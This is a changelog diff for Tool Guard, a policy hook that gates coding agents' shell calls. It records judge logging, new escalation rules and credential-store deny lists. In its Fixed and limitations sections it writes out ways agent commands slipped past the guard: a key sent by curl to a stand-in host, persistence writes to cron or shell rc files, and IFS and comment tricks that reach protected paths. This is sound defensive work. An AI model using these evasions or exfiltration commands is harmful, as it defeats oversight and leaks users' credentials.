@@ -6,7 +6,108 @@ the project adheres to [Semantic Versioning](https://semver.org/).
 
 ## [Unreleased]
 
+### Added
+
+- Every `llm_classify` judge call is recorded in the audit record under
+  `judge_evaluations`, including the safe verdicts that do not fire a rule:
+  status (`ok`, `unavailable`, `timeout`, `refused`, `malformed`), verdict,
+  category, confidence, model, prompt template version and SHA-256, latency,
+  error class, and an HMAC-SHA256 of the judged text under a key `tg hook`
+  keeps in `<audit-log>.judge-key`. Before, a judge outage and a judge denial
+  left the same free-text detail, and a safe verdict left nothing.
+- **Audit format.** New records use canonical schema `v3` (v2 plus
+  `judge_evaluations`). v1 and v2 records still verify; a 0.8 verifier cannot
+  read v3. `tg verify` rejects a judge record that names a category while the
+  judge status is not `ok`. Decision receipts report
+  `canonical_trace_version: v3`.
+- `tg hook` writes the evaluation's duration into `evaluation_duration_ms`
+  (it was always 0). Zero now means no policy evaluation, and so no judge
+  call, took place.
+- The agent-facing reason of a judge rule says whether the judge classified
+  the call or could not be reached, and keeps the rule id:
+  `rule-x: the policy judge classified this as credentials_exfiltration (confidence 0.97)`
+  or `rule-x: Tool Guard could not reach the policy judge (unavailable); failing closed`.
+- The shipped irreversibility floor escalates a write that lands outside the
+  directory the session works in (`rule-outside-workspace-write-escalate`).
+  `cp x /usr/local/bin/x`, `cp x ../../../etc/cron.d/x`,
+  `echo x > /etc/cron.d/x`, `echo x >> ~/.bashrc`, `tee /usr/local/bin/x`,
+  `install -m755 x /usr/local/bin/x` and `ln -s /usr/local/bin/x ./link` were
+  allowed: a recoverable command was permitted wherever its target lay, so a
+  change could be installed where the session's diff never shows it and where
+  it outlives the session — a cron entry, a systemd user unit, a shell rc
+  file, a program on `PATH`. The engine already reported the target as
+  `outside_workdir`; the kind was simply not in the set that escalates a
+  recoverable command. Writes inside the working directory, writes in scratch
+  space and every read outside the working directory are unaffected. Over 400
+  shell commands taken from real Claude Code sessions, with the shipped
+  policies and `-protect-self`: 5 more asks (1.2%), no new denies
+  (`allow 232→227, ask 130→135, deny 38` of 400).
+
 ### Changed
+
+- `npm ci`, `npm i`, `npm link`, `pnpm ci`, `pnpm i`, `yarn install` and
+  `bun i` now carry the risk every other package install carries: an install
+  unpacks third-party code and runs that code's own install scripts. Before,
+  the two spellings a scripted run reaches for carried no risk at all and
+  were allowed while `npm install` was escalated.
+- Scratch space is exempt from the outside-the-working-directory risk, and the
+  exempt list now includes `$TMPDIR`. On macOS the scratch directory is
+  `/var/folders/…/T/`, where `mktemp` writes, so a scratch write there was
+  counted as reaching outside the workspace.
+- The protected-path check of `tg hook` no longer denies a write target that
+  starts with a name the command never assigns (`cp a.txt "$OUT/dir/x.txt"`,
+  `rm -rf "$D/x"`). It reads the name as empty, as `.` and as its value in the
+  hook's environment, and denies when a reading or the fixed part of the word
+  reaches a protected path. Every other unresolved word is denied as before.
+- The reason of a shell protected-path deny names the protected path and the
+  word that reaches it. Before, it quoted whatever text the check returned: a
+  program name, a word of Python code, or a description.
+- The reversibility classifier reads a here-document as the input of its
+  command, and as commands only when a shell reads it from standard input
+  (`bash - <<EOF`). Before, every body line and the closing line were read as
+  programs, so every here-document was `unknown` and asked. `env` with no
+  command is a read.
+- `tg hook` no longer gives the agent the text of a law as a reason. A rule
+  that cites legislation (the irreversibility floor) is reported as its rule
+  id and its own `effect_config.suggested_response`, followed by the part of
+  the call it objects to after `Cause:`, such as
+  `rule-unknown-escalate: This action could not be classified as reversible
+  and it also changes, sends or reaches beyond the working directory; a human
+  must review it before it runs. Cause: reversibility cannot be established:
+  "docker rm -f app": the classifier does not recognise the program "docker";
+  risk delete: ...`. The cited text stays in the audit record.
+- The irreversibility floor no longer escalates every `unknown` call. On real
+  coding-agent traffic (400 shell commands from Claude Code session logs) the
+  0.9.0 floor asked on 86% of them. `rule-unknown-escalate` now also requires
+  the new field `reversibility_risk` to be other than `none`: a write,
+  delete, move, truncate or redirect, a path outside the working directory
+  (temporary directories excepted) or in a credential store or the guard's
+  configuration, a network transfer, a shell reading stdin, a git history
+  rewrite or publish, an SQL write, a shell-guard finding, or a call with no
+  shell command to read (`unclassified_tool`). A new rule
+  `rule-recoverable-risk-escalate` escalates a recoverable command that
+  deletes, moves, truncates, rewrites in place (`sed -i`) or changes
+  permissions, which 0.9.0 allowed. A policy that gates on
+  `reversibility: unknown` alone behaves as before.
+- The reversibility classifier knows the read-only vocabulary of a coding
+  agent: `rg`, `grep`, `sed` scripts that only print, `awk` with no
+  redirection, pipe or `system()`, `jq`, `diff`, `tree`, `fd`, checksums, git
+  read subcommands (`status`, `log`, `show`, `diff`, `blame`, `ls-files`,
+  `rev-parse`, `worktree list`, `config --get`, ...), `go list`/`vet`/`version`,
+  `cargo metadata`, `gh` reads, `python -c` and `python - <<EOF` code that only
+  imports read-only modules, opens files for reading and prints, and the
+  builtins `cd`, `echo`, `printf`, `read`, `set`. A pipeline, a
+  `for`/`while`/`if` list, a group, a `bash -c` text and a command
+  substitution are reversible when every command in them is.
+- `coding_agent_reads.yaml` denies the remaining standard credential stores:
+  `.config/gh` at any depth (before, only `~/.config/gh`), `~/.config/gcloud`,
+  `~/.azure`, `~/.kube/config`, `~/.docker/config.json`, `~/.netrc`,
+  `~/.git-credentials` (each also at any depth), and `~/.npmrc` and `~/.pypirc`
+  in the home directory.
+- `coding_agent_secret_egress.yaml` denies a shell command that sends
+  environment variables to a network client (rule `rule-env-to-network`,
+  new `command_classify` profile `env_egress`). `env | grep` and
+  `printenv NAME | head` stay allowed.
 
 - **Breaking.** `tg hook` fails closed by default. When the hook cannot
   decide (unreadable input, a policy that does not load, an engine error) it
@@ -58,6 +159,15 @@ the project adheres to [Semantic Versioning](https://semver.org/).
 
 ### Fixed
 
+- `pkg/domain`: the Go type `DeepEvalConfig` and the `Policy.DeepEvaluation`
+  field are restored. Core removed them with the `deep_evaluation` policy
+  field, but the DIMAGGI product aliases `domain.DeepEvalConfig` and reads it
+  from its own policy store, so a consumer naming it stopped compiling
+  against Core (`undefined: domain.DeepEvalConfig`). This is a consumer
+  shape only: a policy file that sets `deep_evaluation` is still a hard
+  error from the strict loader, and `pkg/domain/deepeval_compat_test.go`
+  pins the decode contract (the `context` alias, `context_file` winning over
+  it, a wrong type still an error, an absent block staying absent).
 - `policies/coding_agent_secret_egress.yaml`: a listed host in a shell
   comment, or beside a second URL, switched the rule off, so
   `curl -d <key> https://other.example # https://api.openai.com` was allowed.
@@ -186,6 +296,28 @@ the project adheres to [Semantic Versioning](https://semver.org/).
 
 ### Known limitations, measured on this branch
 
+- `tg hook` allows an interpreter that runs a script from scratch space
+  (`bash /tmp/rel/ship.sh`). Making it ask was measured and rejected: 20.3%
+  of 14,448 distinct commands from real sessions name a file under a temp
+  directory, and almost all of those are the session's own build and test
+  scripts. The write arm of the same rule still catches what a script write
+  names, and the credential and protected-path floors still catch the named
+  targets.
+- A rotated audit archive written by a build before provenance stamping can
+  carry `"_canonical_v": "v2"` on records that hold no `schema_version`,
+  `engine_version` or `policy_set_hash`. Such a chain does not verify: the v2
+  encoder requires provenance the writer never stamped. Measured on a live
+  46,693-record archive (2026-11-12 onward) with the 0.8.2 binary and with
+  this build, identically: `first_failure_at: 1, canonical v2 trace requires
+  schema_version "v2"`. The verifier does not re-read those records as v1,
+  because doing so would let someone strip provenance from a genuine v2
+  record and still verify. That range of history stands as a documented
+  waiver, not as a passing chain.
+- Upgrading across canonical `v3` is verifier-first: upgrade the verifier, or
+  rotate the audit log at the upgrade. A 0.8 verifier refuses a v3 record
+  (`unsupported canonical trace version "v3"`); this build verifies v1, v2
+  and v3, and a chain that moves v1 → v2 → v3 inside one file verifies
+  (measured in `pkg/audit/chain_versions_test.go`).
 - `tg hook` allows a call when it loaded no policy at all — a missing or empty
   policy directory — and exits 0, printing a warning on stderr. The shipped
   wrapper's lists decide what happens next, and they are asymmetric: with
@@ -197,6 +329,12 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   in `examples/coding-agent-guard/opencode/` raises on its own instead. Setting
   `-fail-closed` is how an operator says an unanswered call must not become an
   approval.
+- Two quoted shapes are still read as file-name patterns and interrupt:
+  `tr '[:alpha:]' '[:digit:]' < f`, and a pattern that holds quotes inside a
+  bracket, `rg -o "model[\"']?[:=] ?[\"']?gpt-[a-z0-9.-]+" review.log`. Both come
+  from reading a word's text without tracking quotes, and that quote-blind
+  reading is what catches a path written inside a string that another program
+  executes. The interruption stays, rather than the reader learning quoting.
 
 ### Fixed
 
@@ -243,6 +381,37 @@ They reported the same set independently. Each fix carries a test.
 - `tg lint` gains `read-classify-without-read-scope`: a `read_classify` rule
   that no call in the policy's scope can be judged by is dead code, and the
   author gets no other signal.
+- A bracket expression in a shell command was read as `*`, so a quoted regular
+  expression looked like a file-name pattern: `rg '[a-z-]+:$' x`, `ls '[files]'`
+  and `python3 -c "re.search(r'[a-z]+', open('f').read())"` were denied as
+  protected-path hits because the text matched `.claude` under the home
+  directory — a path the shell never expands, since the pattern is quoted. A
+  bracket expression is now read as exactly one character of the class, with its
+  own text kept as the other reading, because a pattern that matches no file
+  stays literal in the shell. `[[.k.]]`, `[[:alpha:]]`, a zsh `#` after a
+  bracket and an expansion inside a bracket are still read wide, so
+  `echo x > ~/.claude/settin[a]gs.json` and
+  `echo x > ~/.claude/settings.jso[n` are still denied. Measured over 400
+  commands taken from real sessions: protected-path denials fell from 66 to 53
+  and the `a command too large to check` bails from 8 to 3, and no command that
+  was allowed before is denied now. Pinned by `pkg/engine/protect_bracket_class_test.go`
+  and eight rows of `cmd/tg/testdata/guard_false_positive_corpus.json`.
+- A `#` was treated as the start of a comment wherever the tokenizer ended a
+  word, which is wider than bash: bash keeps a carriage return, `(` and the
+  redirection operators inside a word. So `printf -v S %s%s g uard #'` and
+  `echo a<CRLF># ; echo pwned > $S/f` reached a protected path and was allowed,
+  and the same through `echo @(#)` and `echo a >?#`. A `#` now opens a comment
+  only at the start of the command or after a space, a tab or a newline. Pinned
+  by `pkg/engine/protect_hardening_review2_test.go`.
+- An assignment to `IFS` anywhere in a command invalidated a reading taken from
+  `NAME=literal; … $NAME`: at run time the split names a different variable, so
+  `S=<safe>; A=Sy; IFS=y; printf -v $A … ; echo pwned > $S/f` wrote where the
+  check had not looked. Any `IFS=` assignment now drops that reading, and the
+  write is judged by its unresolved name. Pinned by the same file.
+- `echo pwn > [$X]` loses the expansion inside the bracket in the path matcher.
+  It is not reachable as a write: the assignment to `X` and the bare redirection
+  are caught by other parts of the floor, measured in
+  `pkg/engine/protect_dyn_bracket_test.go`.
 
 ### Fixed
 
@@ -615,8 +784,15 @@ They reported the same set independently. Each fix carries a test.
   identifiers, e-mail addresses and home paths out of the output it keeps.
   `TG_VERIFY_REPEAT` sends every stage more than once, and the manifest holds
   the count of every outcome. `make verify-harnesses` is the release run: it
-  sends every stage three times, refuses a dirty working tree and fails when
-  one of the three harnesses is not installed.
+  sends every stage three times, measures every installed harness, refuses a
+  dirty working tree and fails when one of the three harnesses is not installed.
+  The release gate only accepts a manifest that measured all of them, so a
+  filtered run cannot be release evidence: `TG_VERIFY_RELEASE=1` refuses one
+  before any model call is spent (`cmd/tg/verify_harnesses_test.go`,
+  `TestVerifyHarnessesReleaseModeRefusesAFilteredRun`).
+  `make verify-harnesses-smoke` is the filtered, cheaper run for the days a
+  login or quota is missing; it says in its own output that the gate will reject
+  its manifest.
 - Claim-integrity tests. `cmd/tg/support_claims_test.go` now checks the
   support matrix in both directions: every `verified` row must be backed by a
   case labelled as a real-install capture at each version the row names, the
